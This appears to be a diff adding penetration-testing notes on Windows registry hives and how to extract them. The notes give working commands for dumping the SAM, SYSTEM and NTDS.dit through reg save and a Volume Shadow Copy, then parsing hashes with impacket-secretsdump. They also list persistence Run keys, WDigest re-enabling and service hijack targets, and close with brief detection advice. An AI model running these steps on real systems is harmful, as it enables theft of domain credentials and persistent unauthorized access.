@@ -1,0 +1,87 @@
+Core mechanism: The registry is not a single file — it's a collection of binary hive files, loaded into memory at boot (or at logon, for per-user hives) and mapped into a unified tree.
+
+Core system hives (C:\Windows\System32\config\):
+
+ Hive file	             Maps to
+____________________________________________
+ SAM	                   HKLM\SAM
+____________________________________________
+ SECURITY	               HKLM\SECURITY
+____________________________________________
+ SYSTEM	                 HKLM\SYSTEM
+____________________________________________
+ SOFTWARE	               HKLM\SOFTWARE
+____________________________________________
+ DEFAULT	               HKU\.DEFAULT
+____________________________________________
+
+Per-user: C:\Users\<username>\NTUSER.DAT → HKCU for that logged-in user.
+
+ File locking: Live hive files are held open with an exclusive OS-level lock while Windows runs — this is a file lock, distinct from a DACL block.
+ Even full Administrator/SYSTEM access cannot bypass a file lock via a direct copy command (confirmed: The process cannot access the file because it is being used by another process).
+
+Bypass methods:
+
+ reg save — exports a hive through the registry API, letting the kernel handle its own internal lock. Requires SeBackupPrivilege (distinct from local Administrator rights).
+ Volume Shadow Copy (VSS) — creates a point-in-time snapshot of the volume; files are read from the snapshot rather than the live, locked file.
+ Shadow copy path format: \\?\GLOBALROOT\Device\HarddiskVolumeShadowCopyN\...
+
+SAM decryption requires both the SAM hive (contains NT hashes) and the SYSTEM hive (contains the bootkey used to decrypt them).
+
+NTDS.dit (C:\Windows\NTDS\NTDS.dit, Domain Controllers only) — the full Active Directory database; every domain account's NT hash, Kerberos keys, and attributes.
+ Also requires the SYSTEM hive's bootkey to decrypt.
+
+Offensive side — key locations and commands
+
+Dumping local SAM/SECURITY (requires SeBackupPrivilege or equivalent elevated context):
+
+cmd
+mkdir C:\temp
+reg save HKLM\SAM C:\temp\sam.hiv
+reg save HKLM\SECURITY C:\temp\security.hiv
+reg save HKLM\SYSTEM C:\temp\system.hiv
+
+Parse on Kali:
+
+bash
+impacket-secretsdump -sam sam.hiv -system system.hiv -security security.hiv LOCAL
+
+Dumping NTDS.dit from a live DC (requires SYSTEM-level shell on the DC):
+
+cmd
+C:\Windows\Sysnative\vssadmin.exe create shadow /for=C:
+copy \\?\GLOBALROOT\Device\HarddiskVolumeShadowCopy1\Windows\NTDS\ntds.dit C:\temp\ntds.dit
+copy \\?\GLOBALROOT\Device\HarddiskVolumeShadowCopy1\Windows\System32\config\SYSTEM C:\temp\SYSTEM
+
+Parse on Kali:
+
+bash
+impacket-secretsdump -system SYSTEM -ntds ntds.dit LOCAL
+
+Note: on a 32-bit shell running on a 64-bit OS, vssadmin.exe under System32 resolves via WOW64 redirection to SysWOW64 and will not be found —
+use C:\Windows\Sysnative\vssadmin.exe to reach the real 64-bit binary.
+
+Other offensive registry locations:
+
+# Persistence (no admin required)
+HKCU\SOFTWARE\Microsoft\Windows\CurrentVersion\Run
+
+# Persistence (admin required, all users)
+HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Run
+HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\RunOnce
+
+# Service configuration / hijack target
+HKLM\SYSTEM\CurrentControlSet\Services\<ServiceName>   (value: ImagePath)
+
+# WDigest plaintext re-enable
+HKLM\SYSTEM\CurrentControlSet\Control\SecurityProviders\WDigest  (UseLogonCredential=1)
+
+# AdminSDHolder SDProp force-trigger
+HKLM\SYSTEM\CurrentControlSet\Services\NTDS\Parameters  (RunProtectAdminGroupsTask=1)
+
+Known finding class — reversible encryption: an account with reversible encryption enabled (a legacy support flag for protocols like CHAP/MS-CHAPv2/HTTP 
+Digest that require server-side plaintext knowledge, not a one-way hash) will expose its plaintext password directly in an NTDS.dit/secretsdump dump, distinct from and in addition to its NT hash.
+
+Defensive relevance
+Monitoring Volume Shadow Copy creation events (Event ID 8222 / provider-specific) is a standard detection for unauthorized hive/NTDS.dit extraction.
+Reversible encryption on any account is a critical, easily auditable misconfiguration (Get-ADUser -Filter {UserAccountControl -band 128} or BloodHound equivalent) that should never be present outside a documented legacy requirement.
